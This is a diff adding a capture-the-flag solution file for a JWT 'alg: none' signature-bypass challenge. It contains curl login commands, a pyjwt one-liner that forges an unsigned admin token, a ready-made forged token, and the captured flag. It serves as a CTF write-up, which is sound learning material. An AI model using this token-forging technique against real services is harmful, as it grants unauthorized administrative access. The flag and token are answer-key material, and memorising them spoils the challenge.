@@ -1,0 +1,55 @@
+Blank Signature - CTF Solution
+==============================
+
+Challenge URL: http://challenge.tcshackquest.com:14559/
+
+Vulnerability: JWT "alg: none" signature bypass (Blank Signature)
+
+Procedure:
+----------
+1. Access the login page and find demo credentials in the JavaScript console
+   - Username: cyberpunk (base64: Y3liZXJwdW5r)
+   - Password: edgerunners (base64: ZWRnZXJ1bm5lcnM=)
+
+2. Login with demo credentials to get a valid user JWT token
+   - The server returns a JWT with role: "user" signed with HS256
+
+3. Exploit the "alg: none" vulnerability:
+   - Decode the JWT payload (no verification needed)
+   - Change "role": "user" to "role": "admin"
+   - Re-encode with algorithm="none" (empty signature)
+   - The server accepts this token without signature verification
+
+4. Access /private endpoint with the forged admin token to get the flag
+
+Commands:
+---------
+
+# Step 1: Login to get user token (optional, for analysis)
+curl -s -X POST http://challenge.tcshackquest.com:14559/auth \
+  -d "username=cyberpunk&password=edgerunners" \
+  -H "Content-Type: application/x-www-form-urlencoded" -v
+
+# Step 2: Generate fresh admin token with alg=none
+python3 -m venv /tmp/venv && /tmp/venv/bin/pip install pyjwt -q && /tmp/venv/bin/python -c "
+import jwt, time
+iat = int(time.time())
+exp = iat + 60
+payload = {'username': 'cyberpunk', 'role': 'admin', 'iat': iat, 'exp': exp}
+print(jwt.encode(payload, '', algorithm='none'))
+"
+
+# Step 3: Use token to get flag (replace TOKEN with output from step 2)
+curl -s http://challenge.tcshackquest.com:14559/private \
+  -H "Cookie: token=TOKEN" | grep -o 'HQ11{[^}]*}'
+
+One-liner (with current working token):
+----------------------------------------
+curl -s http://challenge.tcshackquest.com:14559/private \
+  -H "Cookie: token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6ImN5YmVycHVuayIsInJvbGUiOiJhZG1pbiIsImlhdCI6MTc5NjQ1MTQwNiwiZXhwIjoxNzk2NDUxNDY2fQ." | grep -o 'HQ11{[^}]*}'
+
+Flag:
+-----
+HQ11{8051e66c0f6eb12b51b8b1079e2ff21e}
+
+Note: The flag changes per session. Generate a fresh token with current timestamp for each attempt.
